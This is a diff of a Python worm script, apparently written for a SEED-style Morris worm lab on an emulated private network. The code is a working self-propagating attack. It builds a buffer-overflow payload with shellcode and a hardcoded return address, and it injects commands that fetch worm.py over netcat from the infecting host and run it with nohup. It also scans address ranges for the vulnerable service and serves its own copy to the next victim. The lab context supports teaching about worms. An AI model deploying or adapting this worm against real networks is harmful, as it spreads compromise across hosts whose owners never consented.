@@ -6,15 +6,27 @@ import socket
 import subprocess
 from random import randint, shuffle
 
-# Task 4 config
-SUBNET         = "10.151.0."   # nano Internet range
 VULN_PORT      = 9090          # SEED vulnerable server (runs on every host = a real target)
 WORM_PORT      = 7070          # worm's own serve loop (open == host already infected)
+
+# Task 4: nano-Internet address space
+AS_RANGE   = range(151, 156)
+HOST_RANGE = range(70, 81)
+
+PREVENT_REINFECTION = True    # never re-attack an already-infected host
 REINFECT_1_IN  = 7            # deliberate Morris re-infection rate (~1 in 7)
+
+ATTACK_INTERVAL = 2 
 
 # Task 3
 # This host's own IP - the victim pulls worm.py from here
-myIP = subprocess.check_output("hostname -I", shell=True).decode().split()[0]
+_ips = subprocess.check_output("hostname -I", shell=True).decode().split()
+myIP = [ip for ip in _ips if ip.startswith("10.")][0]
+
+cmd1 = f"nc -w5 {myIP} {WORM_PORT} > worm.py;".ljust(60)   # download worm.py from our predecessor (myIP) over WORM_PORT
+cmd2 = "nohup python3 worm.py > /dev/null 2>&1 &".ljust(60)   # launch it so the worm keeps crawling from the victim
+cmd3 = "*".rjust(60)                       # 59 spaces + '*'
+assert len(cmd1) == 60 and len(cmd2) == 60 and len(cmd3) == 60
 
 # You can use this shellcode to run any command you want
 shellcode= (
@@ -25,32 +37,21 @@ shellcode= (
    "AAAABBBBCCCCDDDD" 
    "/bin/bash*"
    "-c*"
-   # You can put your commands in the following three lines. 
-   # Separating the commands using semicolons.
-   # Make sure you don't change the length of each line. 
-   # The * in the 3rd line will be replaced by a binary zero.
-   "nc -w5 10.151.0.1 7070 > worm.py;                           "
-   "                                                            "
-   "                                                           *"
-   "123456789012345678901234567890123456789012345678901234567890"
-   # The last line (above) serves as a ruler, it is not used
+   + cmd1 + cmd2 + cmd3
 ).encode('latin-1')
 
 
 # Create the badfile (the malicious payload)
 def createBadfile():
    content = bytearray(0x90 for i in range(500))
-   ##################################################################
    # Put the shellcode at the end
-   content[500-len(shellcode):] = shellcode
+   content[500 - len(shellcode):] = shellcode
 
-   # Derived from the server's printed ebp/buffer (see §4.1).
+   # Derived from the server's printed ebp/buffer
    # If the attack fails on your machine, re-derive: offset = ebp - buffer + 4, ret = ebp + ~100
    ret    = 0xffffd65c
    offset = 116
-
    content[offset:offset + 4] = (ret).to_bytes(4,byteorder='little')
-   ##################################################################
 
    # Save the binary code to file
    with open('badfile', 'wb') as f:
@@ -78,30 +79,36 @@ def already_infected(ip):
 # Scans the nano Internet for a host with the vulnerable server up,
 # skipping ourselves and (usually) hosts already infected.
 def getNextTarget():
-   candidates = list(range(2, 255))
+   candidates = [f"10.{x}.0.{y}" for x in AS_RANGE for y in HOST_RANGE]
    shuffle(candidates)
-   for h in candidates:
-      ip = SUBNET + str(h)
+   for ip in candidates:
       if ip == myIP:
          continue
       # Must have the vulnerable server listening to be a real target.
       if not is_port_open(ip, VULN_PORT):
          continue
-      # Normally skip already-infected hosts -- but re-infect ~1 in REINFECT_1_IN
-      # anyway. This is the famous Morris bug: it defeats fake "I'm infected"
-      # signals, but piles up processes until hosts crash (Ewaoluwa's defense demo).
-      if already_infected(ip) and randint(1, REINFECT_1_IN) != 1:
-         continue
+      if already_infected(ip):
+         # Task 5: normally skip. With PREVENT_REINFECTION off, re-infect
+         # ~1-in-REINFECT_1_IN anyway -- the Morris bug (defense demo).
+         if PREVENT_REINFECTION or randint(1, REINFECT_1_IN) != 1:
+            continue
       return ip
    return None
 
 
 ############################################################### 
+# Task 5: If a worm is already serving on this host,
+# don't start a second one (closes the re-infection race). Disabled when we
+# are deliberately demonstrating the Morris bug.
+if PREVENT_REINFECTION and is_port_open("127.0.0.1", WORM_PORT, timeout=1):
+   print("Worm already running on this host; exiting.", flush=True)
+   sys.exit(0)
 
 print("The worm has arrived on this host ^_^", flush=True)
 
 # This is for visualization. It sends an ICMP echo message to 
-# a non-existing machine every 2 seconds.
+# a non-existing machine every 2 seconds so the Map
+# flashes this node (set the filter "icmp and dst 1.2.3.4").
 subprocess.Popen(["ping -q -i2 1.2.3.4"], shell=True)
 
 # Create the badfile 
@@ -111,8 +118,8 @@ createBadfile()
 # Serve this worm's own copy to the next victim 
 subprocess.Popen(["while true; do nc -lnv 7070 -q1 < worm.py; done"], shell=True)
 
-# Task 8: log every infection so Ewaoluwa can build propagation curves.
-# Format (AGREE WITH EWAOLUWA before the 275-node run): epoch_ts,source_ip,target_ip
+# Task 8: log every infection
+# Format: epoch_ts,source_ip,target_ip
 def log_infection(targetIP):
     with open("infections.log", "a") as f:
         f.write(f"{time.time():.3f},{myIP},{targetIP}\n")
@@ -121,7 +128,6 @@ def log_infection(targetIP):
 # Launch the attack on other servers -- spread until the subnet is saturated.
 while True:
     targetIP = getNextTarget()
-
     # No reachable, not-already-infected target right now -- wait and rescan.
     if targetIP is None:
         time.sleep(10)
@@ -135,7 +141,7 @@ while True:
     log_infection(targetIP)
 
     # Give the shellcode some time to run on the target host
-    time.sleep(1)
+    time.sleep(ATTACK_INTERVAL)
 
     # Sleep for 10 seconds before attacking another host
     time.sleep(10)
